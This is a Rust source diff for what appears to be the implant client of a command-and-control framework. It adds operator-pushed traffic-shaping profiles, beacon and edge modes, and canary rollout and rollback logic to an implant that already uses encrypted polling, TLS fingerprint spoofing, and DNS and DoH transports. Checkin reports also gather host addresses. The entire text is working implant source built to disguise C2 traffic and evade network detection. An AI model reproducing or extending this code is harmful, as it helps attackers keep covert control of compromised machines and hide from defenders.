@@ -6,11 +6,12 @@ use prost::Message;
 use rand::Rng;
 
 use crate::capability;
-use crate::carrier::CarrierState;
+use crate::carrier::{CarrierState, ShapingCtx, ShapingMode};
 use crate::config::{EndpointState, ImplantConfig, Keys};
 use crate::noise::{CipherState, Initiator};
 use crate::pb;
 use crate::serverkey;
+use crate::shaping;
 use crate::wire;
 
 pub enum ClientError {
@@ -37,6 +38,26 @@ impl From<wire::WireError> for ClientError {
 
 fn snippet(data: &[u8]) -> String {
     String::from_utf8_lossy(&data[..data.len().min(200)]).trim().to_string()
+}
+
+#[derive(Debug, Clone)]
+struct StagedShaping {
+    rollout_id: String,
+    listener_id: String,
+    profile_id: String,
+    version: u32,
+    profile: shaping::Profile,
+    gate_key: Vec<u8>,
+    max_failures: u32,
+    attempts: u32,
+}
+
+#[derive(Debug, Clone)]
+struct BaselineShaping {
+    profile: Option<shaping::Profile>,
+    version: u32,
+    beacon: bool,
+    edge_key: Vec<u8>,
 }
 
 pub struct Client {
@@ -67,19 +88,64 @@ pub struct Client {
     bytes_since_rekey: u64,
     pub blob_kbps: u32,
     pub tasks_per_min: u32,
+    profile: Option<shaping::Profile>,
+    pub profile_version: u32,
+    edge_key: Vec<u8>,
+    beacon: bool,
+    staged_shaping: Option<StagedShaping>,
+    baseline_shaping: Option<BaselineShaping>,
+    candidate_active: bool,
+    pub probe_due: bool,
+    probe_retry_after_report: bool,
+    rollout_deadline: Option<Instant>,
 }
 
 impl Client {
     pub fn new(mut cfg: ImplantConfig) -> Result<Self, String> {
         let keys = cfg.keys()?;
-        if cfg.edge.is_some() || cfg.beacon_shaping.is_some() {
-            return Err("config: edge/beacon shaping is not supported by the Rust Workhorse yet; use --implant-lang go or remove edge/beacon config".into());
-        }
         let proxy = match cfg.proxy_url.as_ref().map(|s| s.trim()).filter(|s| !s.is_empty()) {
             Some(raw) => Some(crate::proxy::ProxyConfig::parse(raw)?),
             None => None,
         };
         let tls_fp = crate::tls::TlsFingerprintConfig::parse_option(&cfg.tls_fingerprint)?;
+        let mut profile: Option<shaping::Profile> = None;
+        let mut profile_version = 0u32;
+        let mut edge_key: Vec<u8> = Vec::new();
+        let mut beacon = false;
+        if let Some(edge) = cfg.edge.as_ref() {
+            let key = base64::engine::general_purpose::STANDARD
+                .decode(edge.gate_key.trim())
+                .map_err(|e| format!("config: decode edge gate_key: {e}"))?;
+            if key.len() != 32 {
+                return Err("config: edge gate_key must be 32 bytes".into());
+            }
+            let first = edge
+                .profiles
+                .first()
+                .ok_or_else(|| "config: edge config requires at least one profile".to_string())?;
+            let mut spec = first.spec.clone();
+            spec.normalize().map_err(|e| format!("config: edge profile: {e}"))?;
+            profile = Some(spec);
+            profile_version = first.version;
+            edge_key = key;
+        }
+        if let Some(b) = cfg.beacon_shaping.as_ref() {
+            if cfg.edge.is_some() {
+                return Err("config: edge and beacon_shaping are mutually exclusive".into());
+            }
+            let key = base64::engine::general_purpose::STANDARD
+                .decode(b.gate_key.trim())
+                .map_err(|e| format!("config: decode beacon gate_key: {e}"))?;
+            if key.len() != 32 {
+                return Err("config: beacon gate_key must be 32 bytes".into());
+            }
+            let mut spec = b.spec.clone();
+            spec.normalize().map_err(|e| format!("config: beacon_shaping profile: {e}"))?;
+            profile = Some(spec);
+            profile_version = if b.version == 0 { 1 } else { b.version };
+            edge_key = key;
+            beacon = true;
+        }
         let mut builder = reqwest::Client::builder().timeout(Duration::from_secs(20));
         if let Some(raw) = cfg.proxy_url.as_ref().filter(|p| !p.trim().is_empty()) {
             let p = reqwest::Proxy::all(raw.trim()).map_err(|e| format!("config: proxy: {e}"))?;
@@ -92,6 +158,8 @@ impl Client {
             return Err("config: no endpoint available for Rust Workhorse carrier".into());
         }
         cfg.proxy_url = None;
+        cfg.edge = None;
+        cfg.beacon_shaping = None;
         let carrier = CarrierState::new(proxy, tls_fp);
         let mut client = Self {
             keys, http, carrier, endpoints, endpoint_idx: 0,
@@ -106,6 +174,9 @@ impl Client {
             long_tail_pct: 0, work_window: String::new(), work_window_obj: None,
             handshake_at: None, bytes_since_rekey: 0,
             blob_kbps: 0, tasks_per_min: 0,
+            profile, profile_version, edge_key, beacon,
+            staged_shaping: None, baseline_shaping: None, candidate_active: false,
+            probe_due: false, probe_retry_after_report: false, rollout_deadline: None,
             cfg,
         };
         client.adopt_persisted_server_key();
@@ -136,8 +207,11 @@ impl Client {
             if let Some(ex) = ep.expires_at.as_ref() {
                 if ex.seconds > 0 && now > ex.seconds { continue; }
             }
-            let tr = ImplantConfig::derive_transport(&uri, &ep.transport);
-            if !matches!(tr.as_str(), "http" | "ws" | "wss" | "tcp" | "doh" | "dohs" | "dns") {
+            let mut tr = ImplantConfig::derive_transport(&uri, &ep.transport);
+            if ep.transport.trim().is_empty() && self.profile.is_some() && !self.beacon && tr == "http" {
+                tr = "edge".into();
+            }
+            if !matches!(tr.as_str(), "http" | "ws" | "wss" | "edge" | "edge-ws" | "tcp" | "doh" | "dohs" | "dns") {
                 continue;
             }
             next.push(EndpointState { url: uri, transport: tr, priority: ep.priority });
@@ -163,9 +237,29 @@ impl Client {
         self.bytes_since_rekey = 0;
     }
 
+    fn shaping_mode_for(&self, ep: &EndpointState) -> Option<ShapingMode> {
+        let _profile = self.profile.as_ref()?;
+        if self.beacon {
+            return Some(ShapingMode::Beacon);
+        }
+        let tr = ep.transport.as_str();
+        let lower = ep.url.to_lowercase();
+        let url_is_ws = lower.starts_with("ws://") || lower.starts_with("wss://");
+        let edge_ws = matches!(tr, "ws" | "wss" | "edge-ws") || (url_is_ws && matches!(tr, "" | "edge"));
+        let edge_http = !edge_ws && matches!(tr, "" | "edge");
+        if edge_ws || edge_http { Some(ShapingMode::Edge) } else { None }
+    }
+
     pub async fn post(&mut self, path: &str, body: Vec<u8>, transport_id: Option<&str>) -> Result<(Vec<u8>, u16), ClientError> {
         let ep = self.current_endpoint();
-        match self.carrier.post(&self.http, &ep, path, body, transport_id).await {
+        let shape = self.shaping_mode_for(&ep).map(|mode| ShapingCtx {
+            profile: self.profile.as_ref().expect("shaping mode requires profile"),
+            gate_key: &self.edge_key,
+            listener_id: &self.cfg.listener_id,
+            version: self.profile_version,
+            mode,
+        });
+        match self.carrier.post(&self.http, &ep, path, body, transport_id, shape).await {
             Ok(out) => Ok(out),
             Err(e) => {
                 self.rotate_endpoint();
@@ -473,5 +567,349 @@ fn collect_checkin(cfg: &ImplantConfig, target_host: String) -> pb::CheckinRepor
         ip_addresses: capability::local_ipv4_addresses(&target_host),
         integrity: integrity.to_string(),
         started_at: Some(capability::now_timestamp()),
+    }
+}
+
+const SHAPING_PROBE_DEFAULT_TIMEOUT_MS: u64 = 30_000;
+const SHAPING_PROBE_MAX_TIMEOUT_MS: u64 = 600_000;
+
+fn shaping_probe_control(
+    rollout_id: &str,
+    profile_id: &str,
+    version: u32,
+    ok: bool,
+    status: i32,
+    err_msg: &str,
+    err_code: &str,
+    attempts: u32,
+) -> pb::ControlMessage {
+    pb::ControlMessage {
+        body: Some(pb::control_message::Body::ShapingProbeResult(pb::ShapingProbeResult {
+            rollout_id: rollout_id.to_string(),
+            profile_id: profile_id.to_string(),
+            version,
+            ok,
+            error: err_msg.to_string(),
+            http_status: status,
+            error_code: err_code.to_string(),
+            attempts,
+        })),
+    }
+}
+
+fn endpoint_supports_shaping_probe(ep: &EndpointState) -> bool {
+    let tr = ep.transport.to_lowercase();
+    if matches!(tr.as_str(), "tcp" | "doh" | "dohs" | "doh+http") {
+        return false;
+    }
+    let lower = ep.url.to_lowercase();
+    !(lower.starts_with("tcp://")
+        || lower.starts_with("doh://")
+        || lower.starts_with("dohs://")
+        || lower.starts_with("doh+http://"))
+}
+
+fn endpoint_uses_ws_style(ep: &EndpointState) -> bool {
+    let tr = ep.transport.to_lowercase();
+    if matches!(tr.as_str(), "ws" | "wss") {
+        return true;
+    }
+    let lower = ep.url.to_lowercase();
+    lower.starts_with("ws://") || lower.starts_with("wss://")
+}
+
+impl Client {
+    pub fn candidate_active(&self) -> bool {
+        self.candidate_active
+    }
+
+    pub fn has_staged_shaping(&self) -> bool {
+        self.staged_shaping.is_some()
+    }
+
+    pub fn rollout_recent(&self) -> bool {
+        match self.rollout_deadline {
+            Some(deadline) => Instant::now() < deadline + Duration::from_secs(10),
+            None => true,
+        }
+    }
+
+    pub fn probe_retry_after_report(&self) -> bool {
+        self.probe_retry_after_report
+    }
+
+    /// Applies one in-band canary shaping directive. Returns an immediate
+    /// report only when STAGE is rejected (invalid profile/gate key or an
+    /// unsupported carrier); COMMIT/ROLLBACK are processed in place.
+    pub fn apply_shaping_directive(&mut self, dir: &pb::ShapingProfileDirective) -> Option<pb::ControlMessage> {
+        let action = dir.action.trim().to_ascii_uppercase();
+        let rollout_id = dir.rollout_id.trim().to_string();
+        let profile_id = dir.profile_id.trim().to_string();
+        let version = dir.version;
+        match action.as_str() {
+            "STAGE" => {
+                if let Some(st) = self.staged_shaping.as_ref() {
+                    if st.rollout_id == rollout_id && st.profile_id == profile_id && st.version == version {
+                        eprintln!("shaping canary stage duplicate ignored rollout_id={rollout_id} profile={profile_id} version={version}");
+                        return None;
+                    }
+                }
+                if !dir.listener_id.is_empty() && !self.cfg.listener_id.is_empty() && dir.listener_id != self.cfg.listener_id {
+                    let msg = format!("listener mismatch: directive={} implant={}", dir.listener_id, self.cfg.listener_id);
+                    return Some(shaping_probe_control(&rollout_id, &profile_id, version, false, 0, &msg, "E_PROFILE_INVALID", 0));
+                }
+                let spec = match shaping::parse_profile(dir.spec_json.as_bytes()) {
+                    Ok(p) => p,
+                    Err(e) => return Some(shaping_probe_control(&rollout_id, &profile_id, version, false, 0, &e, "E_PROFILE_INVALID", 0)),
+                };
+                if dir.gate_key.is_empty() {
+                    return Some(shaping_probe_control(&rollout_id, &profile_id, version, false, 0, "directive missing listener gate key", "E_PROFILE_INVALID", 0));
+                }
+                let ep = self.current_endpoint();
+                if !endpoint_supports_shaping_probe(&ep) {
+                    let msg = format!("carrier {:?} does not support shaped canary probes", ep.transport);
+                    return Some(shaping_probe_control(&rollout_id, &profile_id, version, false, 0, &msg, "E_PROFILE_UNSUPPORTED", 0));
+                }
+                if endpoint_uses_ws_style(&ep) && (!spec.method_allowed("GET") || spec.paths.is_empty()) {
+                    return Some(shaping_probe_control(
+                        &rollout_id, &profile_id, version, false, 0,
+                        "candidate profile must allow GET on a path for shaped WebSocket probes",
+                        "E_PROFILE_UNSUPPORTED", 0,
+                    ));
+                }
+                if self.candidate_active {
+                    self.restore_baseline_shaping();
+                }
+                if self.baseline_shaping.is_none() {
+                    self.baseline_shaping = Some(BaselineShaping {
+                        profile: self.profile.clone(),
+                        version: self.profile_version,
+                        beacon: self.beacon,
+                        edge_key: self.edge_key.clone(),
+                    });
+                }
+                let max_failures = if dir.max_failures == 0 { 2 } else { dir.max_failures };
+                let timeout_ms = if dir.probe_timeout_ms == 0 {
+                    SHAPING_PROBE_DEFAULT_TIMEOUT_MS
+                } else {
+                    (dir.probe_timeout_ms as u64).min(SHAPING_PROBE_MAX_TIMEOUT_MS)
+                };
+                if let Some(old) = self.staged_shaping.as_mut() {
+                    for b in old.gate_key.iter_mut() {
+                        *b = 0;
+                    }
+                }
+                self.staged_shaping = Some(StagedShaping {
+                    rollout_id: rollout_id.clone(),
+                    listener_id: dir.listener_id.clone(),
+                    profile_id: profile_id.clone(),
+                    version,
+                    profile: spec,
+                    gate_key: dir.gate_key.clone(),
+                    max_failures,
+                    attempts: 0,
+                });
+                self.probe_due = true;
+                self.probe_retry_after_report = false;
+                self.rollout_deadline = Some(Instant::now() + Duration::from_millis(timeout_ms));
+                eprintln!("shaping canary profile staged rollout_id={rollout_id} profile={profile_id} version={version} max_failures={max_failures}");
+                None
+            }
+            "COMMIT" => {
+                let matches_staged = self
+                    .staged_shaping
+                    .as_ref()
+                    .map(|st| {
+                        (rollout_id.is_empty() || st.rollout_id == rollout_id)
+                            && (profile_id.is_empty() || st.profile_id == profile_id)
+                            && (version == 0 || st.version == version)
+                    })
+                    .unwrap_or(false);
+                if matches_staged {
+                    if !self.candidate_active {
+                        let _ = self.activate_staged_profile();
+                    }
+                    self.clear_rollout_state();
+                    eprintln!("shaping canary profile committed rollout_id={rollout_id} profile={profile_id} version={version}");
+                    return None;
+                }
+                if !dir.spec_json.is_empty() && !dir.gate_key.is_empty() {
+                    if let Ok(spec) = shaping::parse_profile(dir.spec_json.as_bytes()) {
+                        self.carrier.close_ws();
+                        self.profile = Some(spec);
+                        self.profile_version = version;
+                        self.edge_key = dir.gate_key.clone();
+                        self.beacon = true;
+                        self.clear_rollout_state();
+                        eprintln!("shaping canary profile committed from directive rollout_id={rollout_id} profile={profile_id} version={version}");
+                    }
+                }
+                None
+            }
+            "ROLLBACK" => {
+                let matches = self
+                    .staged_shaping
+                    .as_ref()
+                    .map(|st| {
+                        (rollout_id.is_empty() || st.rollout_id == rollout_id)
+                            && (profile_id.is_empty() || st.profile_id == profile_id)
+                            && (version == 0 || st.version == version)
+                    })
+                    .unwrap_or(false);
+                if matches || self.candidate_active {
+                    self.restore_baseline_shaping();
+                    self.clear_rollout_state();
+                    eprintln!("shaping canary profile rolled back rollout_id={rollout_id} profile={profile_id} version={version}");
+                }
+                None
+            }
+            _ => None,
+        }
+    }
+
+    fn restore_baseline_shaping(&mut self) {
+        if let Some(base) = self.baseline_shaping.take() {
+            self.carrier.close_ws();
+            self.profile = base.profile;
+            self.profile_version = base.version;
+            self.beacon = base.beacon;
+            self.edge_key = base.edge_key;
+        }
+        self.candidate_active = false;
+        self.probe_due = false;
+        self.probe_retry_after_report = false;
+        self.rollout_deadline = None;
+    }
+
+    fn clear_rollout_state(&mut self) {
+        if let Some(st) = self.staged_shaping.as_mut() {
+            for b in st.gate_key.iter_mut() {
+                *b = 0;
+            }
+        }
+        self.staged_shaping = None;
+        self.baseline_shaping = None;
+        self.candidate_active = false;
+        self.probe_due = false;
+        self.probe_retry_after_report = false;
+        self.rollout_deadline = None;
+    }
+
+    fn activate_staged_profile(&mut self) -> bool {
+        let Some(st) = self.staged_shaping.clone() else { return false };
+        if self.baseline_shaping.is_none() {
+            self.baseline_shaping = Some(BaselineShaping {
+                profile: self.profile.clone(),
+                version: self.profile_version,
+                beacon: self.beacon,
+                edge_key: self.edge_key.clone(),
+            });
+        }
+        self.carrier.close_ws();
+        self.profile = Some(st.profile);
+        self.profile_version = st.version;
+        self.edge_key = st.gate_key;
+        self.beacon = true;
+        self.candidate_active = true;
+        true
+    }
+
+    /// Starts one probe attempt for a staged candidate: activates the staged
+    /// profile and increments its attempt counter.
+    pub fn begin_probe_attempt(&mut self) -> bool {
+        if !(self.probe_due && self.staged_shaping.is_some() && !self.candidate_active) {
+            return false;
+        }
+        self.probe_due = false;
+        if !self.activate_staged_profile() {
+            return false;
+        }
+        if let Some(st) = self.staged_shaping.as_mut() {
+            st.attempts = st.attempts.saturating_add(1);
+        }
+        true
+    }
+
+    pub fn probe_success_report(&self, status: u16) -> Option<pb::ControlMessage> {
+        self.probe_report_for_staged(true, status as i32, "", "")
+    }
+
+    fn probe_report_for_staged(&self, ok: bool, status: i32, err_msg: &str, err_code: &str) -> Option<pb::ControlMessage> {
+        let st = self.staged_shaping.as_ref()?;
+        Some(shaping_probe_control(
+            &st.rollout_id, &st.profile_id, st.version, ok, status, err_msg, err_code, st.attempts,
+        ))
+    }
+
+    /// Restores the baseline after a failed probe and schedules a retry (or
+    /// clears local staging after max_failures; Teamserver then auto-rolls back).
+    pub fn finish_probe_failure(&mut self, status: u16, err_msg: &str, err_code: &str) -> Option<pb::ControlMessage> {
+        let report = self.probe_report_for_staged(false, status as i32, err_msg, err_code);
+        let (attempts, max_failures) = self
+            .staged_shaping
+            .as_ref()
+            .map(|st| (st.attempts, st.max_failures))
+            .unwrap_or((0, 0));
+        self.restore_baseline_shaping();
+        if self.staged_shaping.is_none() || attempts >= max_failures {
+            self.clear_rollout_state();
+        } else {
+            self.probe_retry_after_report = true;
+        }
+        report
+    }
+
+    /// Must be called after processing poll response frames: a failure report
+    /// triggers another probe attempt while attempts remain.
+    pub fn after_poll_control(&mut self) {
+        if self.probe_retry_after_report && self.staged_shaping.is_some() && !self.candidate_active {
+            self.probe_retry_after_report = false;
+            let attempts = self.staged_shaping.as_ref().map(|st| st.attempts).unwrap_or(0);
+            let max_failures = self.staged_shaping.as_ref().map(|st| st.max_failures).unwrap_or(0);
+            if attempts < max_failures {
+                self.probe_due = true;
+            }
+        }
+    }
+
+    /// Sends one poll bundle using the current (candidate) shaping config
+    /// without turning non-200 statuses into TransportLost, so a blocked
+    /// candidate can be reported and rolled back cleanly. Returns
+    /// `Err((http_status, message))`.
+    pub async fn poll_probe(&mut self, bundle: &pb::FrameBundle) -> Result<pb::FrameBundle, (u16, String)> {
+        let (Some(send), Some(recv)) = (self.send.clone(), self.recv.clone()) else {
+            return Err((0, "implant: probe transport not established".into()));
+        };
+        if self.transport_id.is_empty() {
+            return Err((0, "implant: probe transport not established".into()));
+        }
+        let plain = wire::encode_frame_bundle(bundle).map_err(|e| (0, e.to_string()))?;
+        self.send_seq += 1;
+        let seq = self.send_seq;
+        let ct = send.seal(seq, &plain).map_err(|e| (0, e.to_string()))?;
+        let req = pb::SealedEnvelope { key_epoch: self.epoch, sequence: seq, ciphertext: ct }.encode_to_vec();
+        let tid = self.transport_id.clone();
+        let (data, status) = self
+            .post("/v1/poll", req, Some(&tid))
+            .await
+            .map_err(|e| (0, format!("implant: probe post: {e}")))?;
+        self.bytes_since_rekey += data.len() as u64;
+        if status != 200 {
+            return Err((
+                status,
+                format!("implant: probe rejected: status {status}: {}", snippet(&data)),
+            ));
+        }
+        let env = pb::SealedEnvelope::decode(data.as_slice())
+            .map_err(|e| (status, format!("implant: probe envelope: {e}")))?;
+        if env.sequence <= self.last_recv_seq {
+            return Err((status, "implant: replayed probe response".into()));
+        }
+        let resp_plain = recv
+            .open(env.sequence, &env.ciphertext)
+            .map_err(|e| (status, e.to_string()))?;
+        self.last_recv_seq = env.sequence;
+        let resp = wire::decode_frame_bundle(&resp_plain).map_err(|e| (status, e.to_string()))?;
+        Ok(resp)
     }
 }
